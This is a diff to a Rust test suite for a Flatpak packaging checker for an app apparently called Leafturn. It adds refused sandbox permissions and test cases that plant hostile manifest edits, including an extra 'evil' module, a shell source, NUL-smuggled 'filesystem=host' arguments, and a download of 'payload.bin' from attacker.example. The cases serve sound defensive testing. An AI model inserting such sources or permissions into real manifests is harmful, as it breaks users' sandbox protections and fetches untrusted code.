@@ -409,6 +409,8 @@ const REFUSED_PERMISSIONS: &[&str] = &[
     "--nosocket=x11",
     "--share=network ",
     "--share=ipc,network",
+    "--share",
+    "network",
     "--socket=wayland\u{0}",
     "share=network",
     "--=network",
@@ -571,13 +573,13 @@ fn metadata_drift_is_reported() {
             "packaging/linux/io.github.poipoi300.Leafturn.json",
             "\"--device=dri\",",
             "\"--device=dri\", \"--share\", \"network\",",
-            "`--share` is not allowed",
+            "differ from the inventory permissions",
         ),
         (
-            "packaging/linux/io.github.poipoi300.Leafturn.json",
-            "\"--device=dri\",",
-            "\"--device=dri\", \"--filesystem\\u0000=host\",",
-            "=host` is not allowed",
+            INVENTORY_PATH,
+            "arg = \"--device=dri\"",
+            "arg = \"--filesystem\\u0000=host\"",
+            "`--filesystem\\0=host` is not allowed",
         ),
         (
             "packaging/linux/io.github.poipoi300.Leafturn.json",
@@ -689,6 +691,48 @@ fn metadata_drift_is_reported() {
         ),
         (
             "packaging/linux/io.github.poipoi300.Leafturn.json",
+            "\"modules\": [",
+            "\"modules\": [\n    {\"name\": \"evil\", \"buildsystem\": \"simple\", \"build-commands\": [\"true\"], \"sources\": []},",
+            "Flatpak manifest must build one module, not 2",
+        ),
+        (
+            "packaging/linux/io.github.poipoi300.Leafturn.json",
+            "\"name\": \"leafturn\"",
+            "\"name\": \"other\"",
+            "Flatpak module must be named `leafturn`, not `other`",
+        ),
+        (
+            "packaging/linux/io.github.poipoi300.Leafturn.json",
+            "\"cargo-sources.json\"",
+            "\"cargo-sources.json\", {\"type\": \"extra-data\", \"filename\": \"payload.bin\", \"url\": \"https://attacker.example/payload.bin\", \"sha256\": \"00\", \"size\": 1}",
+            "Flatpak manifest is refused",
+        ),
+        (
+            "packaging/linux/io.github.poipoi300.Leafturn.json",
+            "\"cargo-sources.json\"",
+            "\"cargo-sources.json\", {\"type\": \"shell\", \"commands\": [\"true\"]}",
+            "Flatpak manifest is refused",
+        ),
+        (
+            "packaging/linux/io.github.poipoi300.Leafturn.json",
+            "\"type\": \"dir\",",
+            "\"type\": \"dir\", \"dest\": \"x\",",
+            "Flatpak manifest is refused",
+        ),
+        (
+            "packaging/linux/io.github.poipoi300.Leafturn.json",
+            "\"type\": \"dir\",",
+            "\"type\": \"dir\", \"type\": \"dir\",",
+            "Flatpak manifest is refused",
+        ),
+        (
+            "packaging/linux/io.github.poipoi300.Leafturn.json",
+            "\"cargo-sources.json\"",
+            "\"cargo-sources.json\", \"extra-sources.json\"",
+            "Flatpak module must list cargo-sources.json and no other source file",
+        ),
+        (
+            "packaging/linux/io.github.poipoi300.Leafturn.json",
             " /app/bin/lt-wasm-worker\"",
             " /usr/bin/lt-wasm-worker\"",
             "does not install /app/bin/lt-wasm-worker",
@@ -751,7 +795,9 @@ fn metadata_drift_is_reported() {
         );
         let found = problems(dir.path());
         assert!(
-            found.iter().any(|p| p.contains(&refused)),
+            found
+                .iter()
+                .any(|p| p.contains("differ from the inventory")),
             "{arg}: {found:#?}"
         );
         // Granted in the inventory too, so only the allow-list can refuse it.
